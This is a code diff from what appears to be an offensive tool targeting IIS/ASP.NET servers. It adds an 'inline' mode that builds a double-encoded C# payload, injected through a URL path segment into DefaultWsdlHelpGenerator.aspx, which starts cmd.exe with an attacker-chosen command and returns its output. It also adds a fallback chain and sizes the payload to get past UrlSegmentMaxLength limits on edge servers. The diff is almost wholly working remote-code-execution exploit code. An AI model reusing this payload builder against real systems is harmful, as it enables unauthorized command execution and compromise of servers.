@@ -568,7 +568,7 @@ func nemesBuildPath(o nemesOptions, targetRel, body, nonce, urlStyle string, m *
 // kind is "check" (writes a nonce marker to the response body + ends) or "shell"
 // (runs a command from a header and reflects StdOut). The segment is returned
 // ALREADY encoded; nemesBuildCSharpPath concatenates it verbatim.
-func nemesBuildCSharpSegment(kind, marker, nonce, cmdHdr string) string {
+func nemesBuildCSharpSegment(kind, marker, nonce, cmdHdr, inlineCmd string) string {
 	const dq = "%2522" // double-encoded ASCII " (survives one decode, then #line decodes the other)
 	const ls = "%E2%80%A8"
 	switch kind {
@@ -580,13 +580,24 @@ func nemesBuildCSharpSegment(kind, marker, nonce, cmdHdr string) string {
 	case "shell":
 		// DefaultWsdlHelpGenerator.aspx imports System.Diagnostics via its page
 		// directive, so Process / ProcessStartInfo are in scope without the full
-		// "System.Diagnostics." prefix. That saves ~36 chars, which is exactly
-		// what we need to fit the 260-char http.sys segment budget (the fully-
-		// qualified form landed at 296 runes with a realistic randomised header
-		// name — 36 over budget).
+		// "System.Diagnostics." prefix. 218 bytes decoded. Fits the default
+		// 260-byte budget, but some edges run below ~200 bytes — that's what
+		// inline is for.
 		src := "Response.Write(Process.Start(" +
 			"new%20ProcessStartInfo(" + dq + "cmd" + dq + "," +
 			"Request.Headers%5B" + dq + cmdHdr + dq + "%5D)" +
+			"%7BRedirectStandardOutput=true,UseShellExecute=false%7D)" +
+			".StandardOutput.ReadToEnd())%3BResponse.End()%3B"
+		return ":CSCMD" + nonce + dq + ls + src + ls + "%23warning%20x"
+	case "inline":
+		// Command inlined into the payload (no Request.Headers reference) so the
+		// segment stays ~30 bytes smaller than shell on short commands. Grows with
+		// the command length — a budget-starved edge might accept "whoami" (205
+		// bytes decoded) but not "powershell -nop -c …". Command is passed
+		// already percent-encoded into the "/c <cmd>" argument.
+		src := "Response.Write(Process.Start(" +
+			"new%20ProcessStartInfo(" + dq + "cmd" + dq + "," +
+			dq + inlineCmd + dq + ")" +
 			"%7BRedirectStandardOutput=true,UseShellExecute=false%7D)" +
 			".StandardOutput.ReadToEnd())%3BResponse.End()%3B"
 		return ":CSCMD" + nonce + dq + ls + src + ls + "%23warning%20x"
@@ -1002,7 +1013,7 @@ func nemesCheckCSharp(st *httpStats, target string, o nemesOptions) nemesCheckRe
 	var res nemesCheckResult
 	nonce := randAlnum(10)
 	marker := randAlnum(12) // body marker: random so a URL-echoing error page can't forge it
-	segment := nemesBuildCSharpSegment("check", marker, nonce, "")
+	segment := nemesBuildCSharpSegment("check", marker, nonce, "", "")
 	targets := nemesResolveTargets(o)
 	counts := map[string]int{}
 	netFails := 0
@@ -1152,6 +1163,7 @@ func nemesExec(st *httpStats, target string, o nemesOptions, command string, rea
 	// with a lowered UrlSegmentMaxLength that rejects the bigger universal
 	// payload) still gets a working exec.
 	if o.technique == "auto" {
+		// Phase 1: universal with user's execMode.
 		uni := o
 		uni.technique = "universal"
 		res := nemesExec(st, target, uni, command, readRetries, readDelay)
@@ -1164,9 +1176,9 @@ func nemesExec(st *httpStats, target string, o nemesOptions, command string, rea
 		if res.ok || res.viable > 0 {
 			return res
 		}
-		// Universal didn't land anywhere; try csharp. csharp has no temp (VB-only
-		// spawn/read); coerce to shell so the one-request payload runs. User-pinned
-		// shell/psi/stage are preserved as-is.
+
+		// Phase 2: csharp shell. csharp has no VB temp payload; coerce to shell
+		// when the user didn't explicitly pick an exec mode.
 		cs := o
 		cs.technique = "csharp"
 		if cs.execMode == "" || cs.execMode == "temp" {
@@ -1179,13 +1191,32 @@ func nemesExec(st *httpStats, target string, o nemesOptions, command string, rea
 		if csRes.landedExecMode == "" {
 			csRes.landedExecMode = cs.execMode
 		}
-		// On total miss across both techniques, surface universal's status (more
+		if csRes.ok || csRes.viable > 0 {
+			return csRes
+		}
+
+		// Phase 3: csharp inline (command embedded in the payload). ~13 bytes
+		// smaller than shell per short command — the last resort for targets whose
+		// edge rejects the 218-byte shell form but accepts the ~205-byte inline.
+		// Only tried when the user didn't pin a non-inline exec mode.
+		if cs.execMode == "shell" {
+			inl := cs
+			inl.execMode = "inline"
+			inlRes := nemesExec(st, target, inl, command, readRetries, readDelay)
+			if inlRes.landedTechnique == "" {
+				inlRes.landedTechnique = "csharp"
+			}
+			if inlRes.landedExecMode == "" {
+				inlRes.landedExecMode = inl.execMode
+			}
+			if inlRes.ok || inlRes.viable > 0 {
+				return inlRes
+			}
+		}
+		// Total miss across every phase: surface universal's status (more
 		// informative — e.g. "400 Bad Request" vs csharp's "404 Not Found" on an
 		// absent Microsoft.NET path).
-		if !csRes.ok && csRes.viable == 0 {
-			return res
-		}
-		return csRes
+		return res
 	}
 	switch o.execMode {
 	case "shell":
@@ -1194,6 +1225,8 @@ func nemesExec(st *httpStats, target string, o nemesOptions, command string, rea
 		return nemesExecPsi(st, target, o, command)
 	case "stage":
 		return nemesExecStage(st, target, o, command)
+	case "inline":
+		return nemesExecInline(st, target, o, command)
 	}
 	var res nemesExecResult
 	m := nemesNewMarks()
@@ -1309,7 +1342,7 @@ func nemesExecShell(st *httpStats, target string, o nemesOptions, command string
 			nemesProgressSet(idx, total, styleTag, nemesShortTarget(targetRel, o))
 			res.tried++
 			nonce := uuidNonce()
-			shellBody := nemesExecBody("shell", o, m, nonce)
+			shellBody := nemesExecBody("shell", o, m, nonce, command)
 			path, berr := nemesBuildPath(o, targetRel, shellBody, nonce, style, m)
 			if berr != nil {
 				res.status = berr.Error()
@@ -1372,7 +1405,7 @@ func nemesExecPsi(st *httpStats, target string, o nemesOptions, command string) 
 			nemesProgressSet(idx, total, styleTag, nemesShortTarget(targetRel, o))
 			res.tried++
 			nonce := uuidNonce()
-			psiBody := nemesExecBody("psi", o, m, nonce)
+			psiBody := nemesExecBody("psi", o, m, nonce, command)
 			path, berr := nemesBuildPath(o, targetRel, psiBody, nonce, style, m)
 			if berr != nil {
 				res.status = berr.Error()
@@ -1438,7 +1471,7 @@ func nemesExecStage(st *httpStats, target string, o nemesOptions, command string
 			nemesProgressSet(idx, total, styleTag, nemesShortTarget(targetRel, o))
 			res.tried++
 			nonce := uuidNonce()
-			stageBody := nemesExecBody("stage", o, m, nonce)
+			stageBody := nemesExecBody("stage", o, m, nonce, command)
 			path, berr := nemesBuildPath(o, targetRel, stageBody, nonce, style, m)
 			if berr != nil {
 				res.status = berr.Error()
@@ -1479,17 +1512,92 @@ func nemesExecStage(st *httpStats, target string, o nemesOptions, command string
 	return res
 }
 
+// nemesExecInline is the csharp-only "command inlined in the payload" exec
+// mode. Trades the fixed 30-byte 'Request.Headers["X-xxx"]' lookup for an
+// inline string literal that grows with the command. ~205 bytes decoded for
+// "whoami", ~30 bytes less than shell mode — just enough to slip past an
+// edge that caps UrlSegmentMaxLength below 218 bytes.
+//
+// Only supports the csharp technique (universal has no inline VB form); the
+// auto sweep's phase 3 falls back to it after phase-2 shell misses. A manual
+// --nemesiis-technique universal --nemesiis-exec inline is rejected in CLI
+// validation.
+func nemesExecInline(st *httpStats, target string, o nemesOptions, command string) nemesExecResult {
+	var res nemesExecResult
+	m := nemesNewMarks()
+	targets := nemesResolveTargets(o)
+
+	netFails := 0
+	styles := nemesStylesToTry(o.urlStyle)
+	total := len(targets) * len(styles)
+	idx := 0
+	for _, targetRel := range targets {
+		for _, style := range styles {
+			idx++
+			styleTag := "exec/inline " + nemesTargetFamily(targetRel, o)
+			if len(styles) > 1 {
+				styleTag += "/" + style
+			}
+			nemesProgressSet(idx, total, styleTag, nemesShortTarget(targetRel, o))
+			res.tried++
+			nonce := uuidNonce()
+			body := nemesExecBody("inline", o, m, nonce, command)
+			path, berr := nemesBuildPath(o, targetRel, body, nonce, style, m)
+			if berr != nil {
+				res.status = berr.Error()
+				continue
+			}
+			// No cmd header for inline: the command lives inside the payload.
+			status, _, payload, err := nemesSend(st, target, path, nil)
+			traceLabel := styleTag + " " + nemesShortTarget(targetRel, o)
+			if err != nil {
+				nemesTrace(idx, total, traceLabel, path, "ERR: "+err.Error(), nil)
+				netFails++
+				res.status = err.Error()
+				if netFails >= 3 {
+					return res
+				}
+				continue
+			}
+			nemesTrace(idx, total, traceLabel, path, status, payload)
+			netFails = 0
+			res.status = status
+			res.lastBody = string(payload)
+			if strings.Contains(status, " 200 ") {
+				res.ok = true
+				res.viable++
+				res.stdout = strings.TrimRight(string(payload), "\r\n")
+				return res
+			}
+			if strings.Contains(status, " 500 ") {
+				res.viable++
+			}
+			if o.stopOnFirst {
+				return res
+			}
+		}
+	}
+	return res
+}
+
 func uuidNonce() string { return randAlnum(8) }
 
 // nemesExecBody picks the right payload for one exec request. For the universal
 // and page techniques it's the VB kind (shell/psi/stage). For the csharp
-// technique there's only one exec payload (C# shell: ProcessStartInfo + reflect
-// StdOut), so every exec mode collapses to it — the client still interprets the
-// output per mode (psi's Chr(1) split just finds no separator and leaves stderr
-// empty; stage ignores the body). Same per-run randomisation via m (shellHdr).
-func nemesExecBody(kind string, o nemesOptions, m *nemesMarks, nonce string) string {
+// technique the VB shell/psi/stage all collapse to the single C# shell payload
+// (one request, stdout-in-body, ~218 bytes decoded). "inline" is csharp-only —
+// it inlines the command into the payload instead of fetching it from a
+// header, trading ~13 bytes off the fixed overhead for a payload that grows
+// with the command length. Useful on targets whose edge rejects the ~218-byte
+// shell form but accepts a shorter one for short commands.
+func nemesExecBody(kind string, o nemesOptions, m *nemesMarks, nonce, command string) string {
 	if o.technique == "csharp" {
-		return nemesBuildCSharpSegment("shell", "", nonce, m.shellHdr)
+		if kind == "inline" {
+			// Command rides inline inside the payload's string literal; percent-
+			// encode it so no quote / slash / space breaks the segment.
+			return nemesBuildCSharpSegment("inline", "", nonce, "", nemesPct("/c "+command))
+		}
+		return nemesBuildCSharpSegment("shell", "", nonce, m.shellHdr, "")
 	}
 	return nemesPayloadText(kind, nemesNeedsColon(o.technique), m)
 }
